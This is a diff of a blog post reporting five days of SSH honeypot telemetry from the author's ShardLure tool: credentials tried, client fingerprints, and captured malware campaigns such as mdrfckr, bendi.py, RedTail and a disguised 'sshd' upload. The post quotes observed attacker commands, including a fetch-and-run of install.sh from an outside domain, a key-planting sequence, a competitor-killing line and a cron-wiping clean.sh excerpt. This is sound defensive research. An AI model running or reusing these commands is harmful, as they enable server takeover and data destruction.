@@ -1,12 +1,12 @@
 ---
 title: "I Built a Honeypot Framework, Deployed It for 5 Days, and the Internet Showed Up With Malware and Opinions"
-description: "After five days my honeypot had heard from 1,120 IP addresses. I wanted to know how many of those visitors I’d met before."
+description: "Five days, 1,120 source IPs and 59 SSH fingerprints. I could spot familiar keys and scripts in my honeypot logs, but I still couldn’t count the bots."
 date: 2026-05-26
 category: "threat-intel"
 tags: ["ssh", "honeypot", "cowrie", "shardlure", "malware", "botnet", "oracle-cloud", "telemetry", "golang"]
 readTime: "22 min read"
 cover: "/images/shardlure-dashboard.webp"
-coverAlt: "ShardLure telemetry dashboard — globe with attacker arcs, stats widgets, payload capture, and a live feed"
+coverAlt: "ShardLure telemetry dashboard — globe with connection arcs, stats widgets, payload capture, and a live feed"
 ---
 
 One thing I left out of the [48-hour Cowrie post](/blog/ssh-honeypot-48-hours) was how I got all those nice little tables.
@@ -19,7 +19,7 @@ So I built [ShardLure](https://github.com/hett-patell/ShardLure).
 
 Then I deployed it on my Oracle Cloud ARM VM, opened port 22, and left it running for five days.
 
-They came back. Some even brought the same SSH keys.
+I recognised some of the SSH keys.
 
 * * *
 
@@ -29,13 +29,13 @@ It's a Go program that reads Cowrie's JSON logs and the OpenSSH journal. Over th
 
 I still don't know. What I can do is group visits that look alike. For the journal I look at which usernames show up and how often. With Cowrie I also get a HASSH fingerprint, a shorthand for the combination of algorithms the SSH client offers when it connects.
 
-I call each group an *actor*. Two machines running the same software can look identical to me, so don't read “actor” as “one person sitting at a keyboard.”
+I call each group an *actor*. Two machines running the same software can look identical to me. One machine running two clients can look like two actors. Neither the IP count nor the actor count tells me how many people are sitting at keyboards.
 
 It ships with:
 - **Dual ingest** from Cowrie JSON and journald
 - **A live dashboard** with a globe, because I am not immune to spinning globes
 - **An intel console** with MITRE ATT&CK mapping, payload library, credential wordlist export, attack replay scripts, and an infrastructure pivot graph
-- **A VPS installer** that sets up Cowrie, moves your real SSH to a private port, plants bait files, and starts everything in one command
+- **A VPS installer** that sets up Cowrie, moves real SSH to another port and plants bait files
 - **A forensic TUI** for when you want to feel like you're in a 2007 hacker movie but in your terminal
 
 The architecture is simple:
@@ -47,7 +47,7 @@ you      -> port 2222 (SSH)  -> real admin access via keys/Tailscale
 
 The whole thing is about 4,000 lines of Go plus the Python installer. The dashboard is a single HTML file with `globe.gl` rendering NASA's Black Marble texture, because I have learned nothing from the last post about what constitutes "overkill."
 
-![ShardLure telemetry dashboard — globe with attacker arcs, stats widgets, payload capture, live feed](/images/shardlure-dashboard.webp)
+![ShardLure telemetry dashboard — globe with connection arcs, stats widgets, payload capture, live feed](/images/shardlure-dashboard.webp)
 
 * * *
 
@@ -63,7 +63,7 @@ Same VM as last time. Oracle Cloud ARM, free tier, sitting in Mumbai. The honeyp
 
 Fake `/etc/passwd` with 34 user accounts. Fake `.bash_history` full of nginx restarts and docker compose deployments. Fake `.env` files with Stripe API keys and AWS credentials in `/opt/app/`. Fake deploy keys in `/home/deploy/.ssh/`. A login banner that says "AUTHORIZED USE ONLY. All sessions are recorded." -- which, again, was the single honest thing on the entire server.
 
-ShardLure also regenerates Cowrie's SSH host keys during install. This is important. If you deploy Cowrie with the default keys, every Shodan scan in existence will fingerprint your honeypot in approximately four seconds. Fresh keys mean you're just another Ubuntu box in a sea of Ubuntu boxes, which is exactly what you want to be when you're lying to the internet for a living.
+ShardLure also regenerates Cowrie's SSH host keys during install. That removes one giveaway: a scanner can't recognise this box by a known default key. It doesn't make Cowrie indistinguishable from Ubuntu. I was still lying to the internet for a living, and the filesystem was still very much a work of fiction.
 
 Real SSH on port 2222, key-only, Tailscale. Dashboard on 8080, private network only. Port 22 wide open for the bots.
 
@@ -81,7 +81,7 @@ Real SSH on port 2222, key-only, Tailscale. Dashboard on 8080, private network o
 | Total SSH sessions | 17,846 |
 | Successful logins | 925 |
 | Failed logins | 16,708 |
-| Commands executed | 10,335 |
+| Command entries logged | 10,335 |
 | Failed commands | 901 |
 | File downloads | 875 |
 | File uploads | 29 |
@@ -89,9 +89,9 @@ Real SSH on port 2222, key-only, Tailscale. Dashboard on 8080, private network o
 | TTY sessions recorded | 822 |
 | Unique malware samples | 16 |
 | Unique HASSH fingerprints | 59 |
-| Actors classified | 1,303 |
+| ShardLure actor groups | 1,303 |
 
-That works out to one new IP every 6.4 minutes, continuously, for five straight days. The busiest day was May 24 -- 40,921 events, 5,857 sessions, 301 unique IPs. Something was running a campaign, and they picked my fake Xeon to run it against.
+That works out to one new IP every 6.4 minutes on average. The busiest day for my fake Xeon was May 24 -- 40,921 events, 5,857 sessions, 301 unique IPs.
 
 The dashboard's API endpoint updates every 5 seconds. By day 3 I had stopped checking it obsessively and started checking it merely compulsively, which I consider personal growth.
 
@@ -116,9 +116,9 @@ The dashboard's API endpoint updates every 5 seconds. By day 3 I had stopped che
 | Hong Kong | 219 |
 | South Korea | 216 |
 
-The Netherlands is first with nearly 10,000 hits, which sounds implausible until you realise that's where the bulletproof hosting lives. The Eygelshoven cluster alone -- three IPs on `176.65.132.x` -- generated over 5,000 events. Eygelshoven is a village in the southern tip of the Netherlands with a population of about 8,000. It now has more SSH brute-force connections attributed to it than residents. I assume the tourism board is not leveraging this.
+The Netherlands is first with nearly 10,000 hits. Three IPs on `176.65.132.x` alone accounted for over 5,000. All three geolocate to Eygelshoven, a village in the southern tip of the Netherlands with a population of about 8,000. I assume the tourism board is not leveraging this.
 
-Spain is second entirely because of a single IP: `188.84.0.25` in Madrid, with 8,343 hits. One machine, one actor, 8,343 login attempts over five days. That's approximately one attempt every 52 seconds, around the clock, without pause. I don't know what hosting provider is behind that IP but I know they have received at least one abuse report that was immediately printed and used as a napkin.
+Spain is second entirely because of a single IP: `188.84.0.25`, which geolocates to Madrid. That's 8,343 hits over five days, or one every 52 seconds on average. I can put a pin on the globe for that address. I can't tell you how many machines were behind it or where their operators were.
 
 ### Top source IPs
 
@@ -141,9 +141,9 @@ Spain is second entirely because of a single IP: `188.84.0.25` in Madrid, with 8
 
 Three of the top five IPs are in Eygelshoven. I have now typed "Eygelshoven" more times than any English-language blogger in history, and I intend to keep this record.
 
-The Rushden IPs -- `2.57.121.25` and `2.57.121.112` -- are our old friends from [the first post](/blog/ssh-brute-force-telemetry). "Unmanaged LTD," the company that describes itself as "providing reliable hosting solutions." They are still reliably hosting brute-force operations. Some things never change. I find this oddly comforting.
+The Rushden IPs -- `2.57.121.25` and `2.57.121.112` -- are our old friends from [the first post](/blog/ssh-brute-force-telemetry). Unmanaged LTD describes itself as "providing reliable hosting solutions." I can certainly rely on seeing those addresses in my logs.
 
-Oracle Cloud IPs appear in the attacker list again: `129.213.137.74`, `129.153.145.135`, `144.22.238.238`. Compromised Oracle VMs scanning for more Oracle VMs. The free-tier ecosystem continues to eat itself. It's the botnet equivalent of a ouroboros, except the snake is a $0/month ARM instance running Ubuntu with `root:123456`.
+Oracle Cloud IPs appear in the source list again: `129.213.137.74`, `129.153.145.135`, `144.22.238.238`. Oracle Cloud talking to Oracle Cloud. Tempting to picture a free-tier ouroboros, but the logs don't tell me what those VMs cost or whether they'd been compromised.
 
 * * *
 
@@ -174,13 +174,13 @@ Oracle Cloud IPs appear in the attacker list again: `129.213.137.74`, `129.153.1
       47  mysql
 ```
 
-`root` accounts for 47% of all login attempts. The botnet community continues to believe, with unshakable conviction, that somebody, somewhere, has a root account with password `123456` on a public-facing server. And they are right, which is the depressing part.
+`root` accounts for 47% of all login attempts. Judging by the guesses, there's still an unshakable faith in `root:123456` out there. My honeypot did absolutely nothing to discourage it.
 
-`345gs5662d34` at 587 attempts as a *username* is back from the 48-hour experiment and it's only gotten more popular. This is a botnet self-propagation credential -- the same string used as both username and password. Bots bruteforcing the passwords that other bots set. The digital food chain has achieved perfect circularity.
+`345gs5662d34` is back from the 48-hour experiment, with 587 attempts as a *username*. It turns up as a password too, sometimes in the very same login. My favourite theory is bots guessing passwords other bots set. The digital food chain would have achieved perfect circularity.
 
-`curl` at 118 attempts is new and I had to stare at this one for a while. There is apparently a non-trivial number of servers running with a system user named `curl`. I don't know how this happens. I don't want to know how this happens. Somebody created a user called `curl` and gave it SSH access and now every botnet on earth knows about it. Congratulations, you have achieved curl immortality, and not the good kind.
+`curl` at 118 attempts is new and I had to stare at this one for a while. I have no idea how many servers actually have a user named `curl`. I do know that somebody thought it worth a try.
 
-`steam` at 58 attempts tells me that people are running game servers on VPS instances with SSH users named `steam` and passwords that rhyme with "steam123". The bots know this. The bots always know.
+`steam` at 58 attempts makes me think of game servers on VPS instances with passwords that rhyme with "steam123". What I actually have is a list of guesses.
 
 ### Passwords
 
@@ -204,15 +204,15 @@ Oracle Cloud IPs appear in the attacker list again: `129.213.137.74`, `129.153.1
       95  welltech12
 ```
 
-`123456` takes the crown with 779 attempts. I want to be clear: 779 separate SSH sessions tried the password `123456` against my server in five days. This is the most popular password on the internet and has been since approximately 1997. Nothing we have done as a species -- not breach notifications, not password managers, not the NIST guidelines, not shaming people at conferences -- has moved the needle. `123456` is eternal. `123456` will outlast us all.
+`123456` takes the crown with 779 password attempts in five days. One SSH session can include several guesses. After all the breach notifications, password managers, NIST guidelines and shaming people at conferences, my little table still starts with `123456`. It will outlast us all.
 
-The botnet propagation cluster is all here: `LeitboGi0ro` (263), `123@@@` (252), `3245gs5662d34` (590), `345gs5662d34` (587). These are passwords that worms set on machines they've compromised. Botnet A sets `LeitboGi0ro`, Botnet B tries `LeitboGi0ro` everywhere. Parasites feeding on parasites.
+`LeitboGi0ro` (263), `123@@@` (252), `3245gs5662d34` (590), `345gs5662d34` (587). These are the ones I'd look at for signs of worms trying credentials left by earlier infections. Trouble is, once a password makes it into a shared wordlist, anyone can try it.
 
-`fjbdfdjkdsfs541544@@` and `fjbdfdjkdsfs541544AA@@` are interesting. 106 and 104 attempts respectively, and they look like someone mashed their keyboard and then added `@@` for "security." These are from the same campaign -- the `sshd` propagator we captured. More on that shortly.
+`fjbdfdjkdsfs541544@@` and `fjbdfdjkdsfs541544AA@@` got 106 and 104 attempts respectively. They look like someone mashed their keyboard and then added `@@` for "security." I'd want to match those logins to the `sshd` uploads below before lumping them together.
 
-`Wangsu@2017` at 100 attempts: this is a default credential for Wangsu (ChinaNetCenter/网宿) CDN appliances. The bots have figured out that network appliances often have SSH enabled with vendor default passwords, and now `Wangsu@2017` is in every wordlist. Whoever shipped that default password in 2017 made a choice that will echo through botnet codebases for decades.
+`Wangsu@2017` at 100 attempts looks like a guess aimed at Wangsu (ChinaNetCenter/网宿) CDN appliances. Cowrie accepted it 20 times with the username `cloud`.
 
-`welltech12` at 95 attempts, paired with username `curl:welltech12` -- 23 successful logins. This is clearly a botnet default credential that someone thought was clever because it doesn't look like a default credential. It is now in every wordlist on earth. Security through obscurity works exactly until it doesn't, and then it never works again.
+`welltech12` at 95 attempts solves at least part of the `curl` mystery. Cowrie accepted `curl:welltech12` 23 times. I still don't know who came up with that pairing.
 
 ### Successful login combos
 
@@ -233,11 +233,11 @@ The botnet propagation cluster is all here: `LeitboGi0ro` (263), `123@@@` (252),
        6  root:123@@@
 ```
 
-`345gs5662d34:345gs5662d34` was the most successful combo with 107 logins. This is the botnet looking for machines already compromised by the *same botnet*. It's re-checking its own inventory. Every 107 of those sessions is a bot going "hey, is this still ours?" and my honeypot saying "sure, come on in," and the bot going "great" and deploying the exact same payload it deployed last time. Sisyphus, but with SSH.
+`345gs5662d34:345gs5662d34` came first with 107 logins. I like to imagine a bot going "hey, is this still ours?" and my honeypot saying "sure, come on in." Sisyphus, but with SSH. A bunch of unrelated scanners with the same wordlist could give me exactly the same row in that table.
 
-`orangepi:orangepi` at 8 successful logins -- someone out there has an Orange Pi single-board computer plugged into their network with the default SSH credentials still active. The bots know about Orange Pi. The bots know about *everything*.
+`orangepi:orangepi` at 8 successful logins looks like a guess at Orange Pi defaults. A reminder that "successful" here means Cowrie said yes. My fake Xeon is many things, but it is not an Orange Pi.
 
-`iksi:zhbjETuyMffoL8F` -- 8 successful logins, a credential that looks suspiciously like a randomly generated password from some botnet's provisioning script. A different worm set this password on compromised hosts, and now it's in the credential rotation. The parasites are indexing each other's work.
+`iksi:zhbjETuyMffoL8F` -- 8 successful logins and a password that looks suspiciously like the output of a provisioning script. Whose script, if any, is anybody's guess.
 
 * * *
 
@@ -262,19 +262,17 @@ The botnet propagation cluster is all here: `LeitboGi0ro` (263), `123@@@` (252),
       21  GET / HTTP/1.1
 ```
 
-A notable shift from the 48-hour experiment: `libssh_0.9.6` has overtaken Go as the top client. 8,016 sessions from `libssh` -- this is the mass-scanning infrastructure layer. `libssh` is fast, light, C-based, and doesn't waste cycles on things like "having a user-visible interface." It exists to open connections and spray credentials at scale, and it does this with admirable efficiency.
+A notable shift from the 48-hour experiment: `libssh_0.9.6` has overtaken Go as the most common client banner, 8,016 sessions to 6,126. The Go banner gives me no identifying information beyond "I am Go." Fast, concurrent, personality-free.
 
-`Go` at 6,126 sessions is the brute-forcing layer we saw before. The bare Go SSH library with no identifying information beyond "I am Go." Fast, concurrent, personality-free.
+`PuTTY_Release_0.83` at 281 sessions is new and surprising. My first mental image was 281 actual humans opening PuTTY on their Windows desktops to SSH into my honeypot. Then I remembered that the client gets to write its own introduction. I don't even know if anyone opened PuTTY.
 
-`PuTTY_Release_0.83` at 281 sessions is new and surprising. PuTTY is a Windows GUI SSH client that normal humans use. 281 sessions from PuTTY means either (a) there's a PuTTY-based automated brute-forcer, or (b) 281 actual humans opened PuTTY on their Windows desktops and tried to SSH into my honeypot. I genuinely do not know which is worse.
-
-And 21 connections from `GET / HTTP/1.1`. Twenty-one web scanners connected to SSH port 22 and sent an HTTP GET request. They are still out there. They have learned nothing. I remain in awe.
+And on 21 connections the introduction was `GET / HTTP/1.1`. An HTTP request on SSH port 22. I remain in awe.
 
 * * *
 
 ## 59 HASSH fingerprints
 
-59 unique HASSH fingerprints across 1,120 IPs. The "1,120 attackers" narrative is misleading -- it's 59 tools running on shared infrastructure.
+59 unique HASSH fingerprints across 1,120 IPs. Calling that "59 tools" would be making the same mistake as calling it "1,120 attackers." Different tools can use the same library defaults, and changing one client's configuration can give me a new fingerprint. The labels below are my best guesses from the banners I saw alongside them.
 
 ```
    7,931  f555226df1963d1d3c09da...  (libssh 0.9.6)
@@ -287,7 +285,7 @@ And 21 connections from `GET / HTTP/1.1`. Twenty-one web scanners connected to S
      281  57446c12547a668110aa23...  (PuTTY)
 ```
 
-Two fingerprints -- `libssh 0.9.6` and `Go` -- account for 65% of all traffic. These are the workhorses of the scanning ecosystem. Everything else is specialised: `paramiko` for the worm propagation phase, `AsyncSSH` for credential stuffing, `PuTTY` for... whatever PuTTY is doing here. The entire internet's offensive SSH infrastructure runs on roughly five libraries.
+The first two fingerprints alone turned up 11,429 times. That's a handy way to find similar sessions. To see what those clients actually did, I had to go back to the commands.
 
 * * *
 
@@ -321,25 +319,25 @@ Two fingerprints -- `libssh 0.9.6` and `Go` -- account for 65% of all traffic. T
 
 This is where the assembly line becomes visible.
 
-The top 17 commands all have counts between 509 and 625, forming a tight cluster. That's the mdrfckr/Outlaw botnet's standard playbook: strip immutable flags from `.ssh/`, plant their RSA key, then run a comprehensive recon sequence -- CPU count, memory, disk, architecture, crontab, currently logged-in users. They check `which ls` and `ls -lh $(which ls)` to determine if the box has BusyBox or real coreutils (because their payloads need the real thing). They check `lscpu | grep Model` and `cat /proc/cpuinfo` to size the CPU before deciding whether to deploy a miner.
+The top 17 commands all have counts between 509 and 625. I recognise the pattern from sessions with the `mdrfckr` key: attempts to remove file attributes from `.ssh/` and plant an RSA key, then a shopping list of questions about CPU count, memory, disk, architecture, crontab and logged-in users. The checks on `ls` could distinguish BusyBox from coreutils. The CPU questions would make sense if you were sizing up a box for mining.
 
-My fake 32-core Xeon answered "32" to every one of those checks. 509 sessions got excited about 32 cores of free compute. 509 sessions then discovered that the compute was a lie and the filesystem was a hallucination. I feel no remorse.
+My fake Xeon had 32 threads to offer and precisely zero compute to back them up. I feel no remorse.
 
-The `rm -rf /tmp/secure.sh; pkill -9 secure.sh; pkill -9 auth.sh; echo > /etc/hosts.deny; pkill -9 sleep` at 262 hits is the rivalry script. Before deploying their own payload, this campaign kills every other competing backdoor and persistence mechanism on the box. `pkill -9 sleep` is particularly aggressive -- that kills any `sleep` process on the system, which is designed to break other bots' timing loops. It's scorched-earth tactics in someone else's server.
+The line starting with `rm -rf /tmp/secure.sh` turned up 262 times. It looks like an attempt to evict competing scripts. `pkill -9 sleep` is particularly aggressive -- on a real box it could break other bots' timing loops along with anything else relying on `sleep`. I wouldn't call that a surgical strike.
 
-`Enter new UNIX password:` at 249 hits is not a command. It's the `passwd` prompt output. 249 sessions tried to change the root password and the honeypot logged the prompt as a command. The bots are trying to change the password to their own credential -- locking the door behind them on a house they just broke into.
+`Enter new UNIX password:` at 249 hits is a `passwd` prompt in the command log. That's a good reason not to read this table as a tally of successful commands. I can't count password changes from those prompts, let alone say anyone got locked out.
 
-And the bendi.py pipeline is here: `curl -sL -o /tmp/install.sh https://del.sou.pp.ua/install.sh && bash /tmp/install.sh` -- the same C2 infrastructure from the 48-hour experiment, still active a month later, still hosted on free Ukrainian `.pp.ua` subdomains.
+And there were six attempts to fetch and run `install.sh` from `del.sou.pp.ua`, the same domain I saw with bendi.py in the 48-hour experiment.
 
 * * *
 
 ## The malware zoo, round two
 
-Over five days, I captured 16 unique malware samples. Same three campaigns as the 48-hour experiment, plus a new one.
+Over five days, I captured 16 unique malware samples. I recognised three patterns from the 48-hour experiment and found one new one. I'm grouping these by the keys, scripts and files I saw, not by who I think was running them.
 
-### Campaign 1: mdrfckr -- the SSH key industrial complex
+### 1. mdrfckr -- the SSH key industrial complex
 
-622 sessions planted the same RSA public key:
+I logged 622 attempts to plant the same RSA public key:
 
 ```
 ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1
@@ -350,19 +348,19 @@ ySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k
 mdrfckr
 ```
 
-This is the Outlaw/Kinsing key. It's been documented since 2019. The comment `mdrfckr` is presumably not the operator's given name, though at this point I wouldn't be surprised.
+I've seen this key associated with Outlaw and Kinsing in reports going back to 2019. Anyone can copy a public key into a script. The comment `mdrfckr` is presumably not the operator's given name, though at this point I wouldn't be surprised.
 
-The injection command runs `chattr -ia .ssh; lockr -ia .ssh` first -- stripping immutable flags. `lockr` is still not a real command. It's still failing silently. It's been copy-pasted through botnet codebases for years and nobody has noticed, because nobody is running unit tests on their botnet.
+The sequence starts with `chattr -ia .ssh; lockr -ia .ssh`, apparently trying to clear the immutable and append-only flags. `lockr` isn't a standard Ubuntu command. Seeing it in the log tells me somebody tried it, not that the directory was unlocked.
 
-622 sessions out of 925 successful logins means 67% of all bots that got in immediately planted this key. It's the most common single action in the entire dataset. The mdrfckr key is to SSH honeypots what "Hello World" is to programming tutorials.
+I was tempted to divide 622 by 925 successful logins and say two thirds of the bots planted this key. Except I'm counting commands in one column and logins in the other. What I can say is that I saw the key more often than `uname -a`. The mdrfckr key is to SSH honeypots what "Hello World" is to programming tutorials.
 
-**Key 2 -- `rsa-key-20230629`**: 3 sessions. The quieter operator, same key from the 48-hour run.
+**Key 2 -- `rsa-key-20230629`**: 3 sessions. Same key from the 48-hour run.
 
-**Key 3 -- an ed25519 key**: 6 sessions. This is new. Someone is planting a modern ed25519 key instead of RSA. The key was injected alongside a download from `del.sou.pp.ua` -- this is the bendi.py operator using a different key algorithm. Progress.
+**Key 3 -- an Ed25519 key**: 6 sessions. This one's new. It turned up alongside a download from `del.sou.pp.ua`, which is why I'd look at those sessions alongside bendi.py.
 
-### Campaign 2: bendi.py -- still propagating, still in Chinese
+### 2. bendi.py -- still in Chinese
 
-Three variants of the Chinese SSH worm appeared, uploaded via SFTP from compromised Oracle Cloud IPs:
+Three variants of the SSH worm arrived via SFTP, two from Oracle Cloud IPs:
 
 | Variant | SHA256 (prefix) | Size | Source IP |
 |---|---|---|---|
@@ -372,7 +370,7 @@ Three variants of the Chinese SSH worm appeared, uploaded via SFTP from compromi
 
 Same architecture as before: `masscan` for port scanning, `paramiko` for SSH brute-forcing, `systemd` services for persistence, Telegram bot for notifications, and the Komari monitoring agent phoning home to `sexy.pp.ua`.
 
-The C2 infrastructure is unchanged after a month:
+A month apart, I found references to the same three domains:
 
 | Domain | Purpose |
 |---|---|
@@ -380,9 +378,9 @@ The C2 infrastructure is unchanged after a month:
 | `del.sou.pp.ua` | Exclusion list, target ranges, install scripts |
 | `sexy.pp.ua` | Komari monitoring dashboard |
 
-30 Cowrie events referenced `sou.pp.ua`. The worm is still actively installing itself from `del.sou.pp.ua/install.sh`, still targeting Oracle Cloud CIDR ranges, still running on free Ukrainian subdomains. A month of running a criminal botnet on free infrastructure with zero domain rotation. Either the operator is extremely confident or extremely lazy. These are not mutually exclusive.
+30 Cowrie events referenced `sou.pp.ua`. The target list still included Oracle Cloud CIDR ranges. The commands tell me where the installer was supposed to come from, not whether it ran successfully or what those domains were serving between my two experiments.
 
-### Campaign 3: RedTail -- multi-architecture mining, again
+### 3. RedTail -- multi-architecture mining, again
 
 The RedTail cryptominer family returned via SFTP from two IPs:
 
@@ -393,7 +391,7 @@ The RedTail cryptominer family returned via SFTP from two IPs:
 | `redtail.arm8` | AArch64 | — | 130.12.180.51 / 213.209.159.158 |
 | `redtail.arm7` | 32-bit ARM | 1.3 MB | 130.12.180.51 / 213.209.159.158 |
 
-Same UPX-packed ELF binaries. Same `setup.sh` loader that detects architecture and deploys the right binary. Same `clean.sh` that kills competing miners and scrubs every crontab on the system before moving in.
+Same UPX-packed ELF binaries. Same `setup.sh` loader designed to pick a binary based on architecture. Same `clean.sh` with commands to stop a competing miner and scrub cron entries.
 
 The `clean.sh` is unchanged from last time:
 
@@ -409,11 +407,11 @@ systemctl stop c3pool_miner
 # ... scrubs every cron directory, wipes /tmp, /var/tmp, /dev/shm
 ```
 
-Gentrification, but for malware. Still. A month later and the same clean.sh is strip-mining the same temporary directories. The audacity of deploying the exact same rivalry script for 30+ days without changing a single line is either admirable discipline or total indifference. The malware economy has reached "set it and forget it" maturity.
+Gentrification, but for malware. A month between captures and not a single line of `clean.sh` changed. I wish I could say that about my installer.
 
-### Campaign 4: the `sshd` propagator (new)
+### 4. The mystery `sshd` upload (new)
 
-This one didn't appear in the 48-hour run. Three sessions uploaded a binary called `sshd` -- a name chosen specifically to blend in with legitimate SSH daemon processes:
+This one didn't appear in the 48-hour run. Three sessions attempted to upload a file called `sshd`, a name that would blend right in with legitimate SSH daemon processes:
 
 | Source IP | SHA256 (prefix) | Size |
 |---|---|---|
@@ -421,9 +419,9 @@ This one didn't appear in the 48-hour run. Three sessions uploaded a binary call
 | 142.93.220.184 (Bengaluru, IN) | `94f2e4d8d4436874...` | 29 MB |
 | 27.155.92.28 (Fuzhou, CN) | `e3b0c44298fc1c14...` | 0 B (empty) |
 
-The 29MB binary is an x86-64 ELF executable, dynamically linked, stripped. At 29 megabytes for an SSH brute-forcer, this is either doing something significantly more complex than the Go-based scanners, or it was compiled with every dependency statically linked and nobody bothered to check the output size. I suspect the latter but I can't prove it without detonating the binary, which I am not going to do on my real server.
+The two 29 MB uploads have the same hash. The binary is a stripped, dynamically linked x86-64 ELF executable. I didn't run it. My real server has suffered enough.
 
-The session from `157.90.141.153` is particularly interesting. After uploading the `sshd` binary, it ran:
+The session from `157.90.141.153` is particularly interesting. After the upload, Cowrie logged an attempt to launch the binary:
 
 ```
 chmod +x ./.3199154146702282899/sshd;nohup ./.3199154146702282899/sshd \
@@ -434,11 +432,11 @@ chmod +x ./.3199154146702282899/sshd;nohup ./.3199154146702282899/sshd \
   41.93.28.4 112.53.123.177 ... &
 ```
 
-Those are IP addresses of *other compromised hosts*. The `sshd` binary takes a list of targets as command-line arguments and starts scanning them. This is a worm using the compromised host as a scanning node in a distributed brute-force network. Every new host it compromises becomes another scanning node, and the target list gets passed along like a relay baton.
+That's a long list of IP addresses to pass to an SSH daemon. My guess is a target list for a scanner. The command alone doesn't tell me what the binary would do with those addresses or whether any of those hosts were compromised.
 
-The directory name `.3199154146702282899` is a random numeric string -- different for each session. The session from `142.93.220.184` used `.656510752739371355`. This randomisation makes the binary harder to find with a static `find /tmp -name sshd` cleanup script, because the parent directory is different on every host. Clever. Not clever enough to not get caught by a honeypot, but clever.
+The numeric directory name changed between uploads: `.3199154146702282899` in this session, `.656510752739371355` in the one from `142.93.220.184`. Different directories, same file.
 
-The empty upload from `27.155.92.28` -- SHA256 `e3b0c44298fc1c14...` -- is the SHA256 of a zero-byte file. The upload failed or was interrupted. Even botnets have bad days.
+The upload from `27.155.92.28` gave me the SHA256 of an empty file. Maybe the transfer was interrupted. All I can match to the other two uploads is the name.
 
 * * *
 
@@ -454,11 +452,9 @@ The empty upload from `27.155.92.28` -- SHA256 `e3b0c44298fc1c14...` -- is the S
      1  ipv4.icanhazip.com:443
 ```
 
-`ip-who.com` and `icanhazip.com` -- connectivity and IP verification. "Does this proxy work? What's my IP through it?" Standard SOCKS proxy validation.
+`ip-who.com` and `icanhazip.com` look like proxy checks. "Does this proxy work? What's my IP through it?"
 
-`141.101.90.1:3478` -- Cloudflare STUN server, WebRTC NAT traversal. Someone is still trying to set up voice/video relay through my honeypot.
-
-`81.19.77.166:587` -- SMTP submission. Still trying to relay spam. Port 587 is authenticated email, which means someone is trying to use compromised SSH servers as mail relays. This is how your spam folder gets populated: through a chain of servers that each thought they were adequately secured.
+`141.101.90.1:3478` suggests STUN, often used for NAT traversal. `81.19.77.166:587` suggests SMTP submission. I've got tunnel requests, not evidence of a video call or a single email making it into your spam folder.
 
 * * *
 
@@ -473,9 +469,9 @@ The empty upload from `27.155.92.28` -- SHA256 `e3b0c44298fc1c14...` -- is the S
 
 Average session: 11.7 seconds. Median: 2.3 seconds. Max: 305 seconds.
 
-Compared to the 48-hour experiment (average 6.3s, median 1.5s), the five-day dataset shows slightly longer sessions. The extra duration comes from the `sshd` propagator campaign, which uploads a 29MB binary over SFTP -- that takes time even on a fast connection.
+Compared to the 48-hour experiment (average 6.3s, median 1.5s), sessions ran longer. I wanted to blame those 29 MB uploads, but two transfers out of 17,846 sessions don't explain a five-second jump in the average.
 
-903 sessions lasted over 2 minutes. These are the bots installing dependencies via `apt-get`, uploading bendi.py, deploying RedTail, or running the full mdrfckr recon-and-key-plant playbook. The longest session -- 305 seconds -- was a bot patiently waiting for `apt-get update` to complete on a filesystem that doesn't actually exist. I admire the commitment. I do not admire the execution.
+903 sessions lasted over 2 minutes. The longest -- 305 seconds -- included a wait for `apt-get update` on a filesystem that doesn't actually exist. I admire the commitment. I do not admire the execution.
 
 822 terminal recordings are archived. I can replay any of them like VHS tapes of robots committing crimes. ShardLure's intel console has an attack replay feature that converts sessions into shell scripts, complete with `sleep` intervals between commands to simulate the original timing. You can watch a bot's entire playbook unfold in real-time. It is exactly as mesmerising as watching someone else's Roomba get stuck under a couch.
 
@@ -495,41 +491,41 @@ This is where having a real tool instead of grep scripts pays off. ShardLure cla
 | `service_account_enum` | ~15 | Targeting service accounts (`postgres`, `mysql`, `redis`) |
 | `crypto_target` | ~13 | Specifically hunting `sol`, `solana`, `solv`, `validator` |
 
-The `crypto_target` playbook is ShardLure detecting bots that specifically try cryptocurrency-related usernames. 13 distinct actors whose entire username corpus is Solana validator usernames. They're not running dictionary attacks. They're not trying `root`. They are laser-focused on `sol`, `solana`, `solv`, `jito`, `raydium`, `validator`, `shredstream`. These are specialist operators who have figured out that Solana validators running on commodity VPS instances are the softest targets in the cryptocurrency ecosystem.
+The 13 groups tagged `crypto_target` stood out for what was missing. No `root`. Just names like `sol`, `solana`, `solv`, `jito`, `raydium`, `validator`, `shredstream`. Looks like a dictionary aimed at Solana validators. I can recognise a specialised wordlist without knowing whether 13 specialists were behind it.
 
-The `fast_dictionary_spray` actors are the most aggressive: rates above 100 attempts per hour. `176.65.132.119` hit 1,587 attempts/hour. `171.243.150.160` from Vietnam hit 195/hour. These are the "spray and pray" operators who compensate for bad wordlists with sheer volume.
+The `fast_dictionary_spray` groups stand out for sheer volume: rates above 100 attempts per hour. `176.65.132.119` hit a rate of 1,587 attempts/hour. `171.243.150.160` hit 195/hour.
 
 * * *
 
 ## What I learned (five days vs. forty-eight hours)
 
-**1. The campaigns don't rotate. They persist.**
+**1. I recognised the scripts before I recognised the IPs.**
 
-The 48-hour experiment captured bendi.py, RedTail, and mdrfckr. Five days later, the exact same campaigns are running, from the same C2 infrastructure, with the same payloads, using the same SSH keys. `del.sou.pp.ua` is still serving install scripts. The mdrfckr RSA key hasn't changed. `clean.sh` hasn't been updated. The only new arrival in five days was the `sshd` propagator. The internet's offensive infrastructure is not agile. It is a cron job.
+Both runs turned up bendi.py, RedTail and the mdrfckr RSA key. Same references to `del.sou.pp.ua`. Same `clean.sh`. The `sshd` uploads were new to me. If you asked me what came back, I could show you the files. If you asked me *who* came back, I'd be back to shrugging.
 
-**2. Volume scales linearly with time, variety doesn't.**
+**2. Volume grew faster than variety.**
 
-48 hours gave me 38,208 events and 12 unique samples. Five days (2.5x longer) gave me 119,001 events (~3.1x) but only 16 unique samples (1.3x). The diminishing returns on novel malware set in fast. After the first 48 hours, you're mostly seeing the same bots recycling the same playbooks. The value of a long-running honeypot is not discovery -- it's pattern confirmation and rate measurement.
+48 hours gave me 38,208 events and 12 unique samples. Five days (2.5x longer) gave me 119,001 events (~3.1x) but only 16 unique samples (1.3x). I got a lot more material for comparing playbooks than I did for expanding the malware zoo.
 
 **3. Having a real tool changes the analysis.**
 
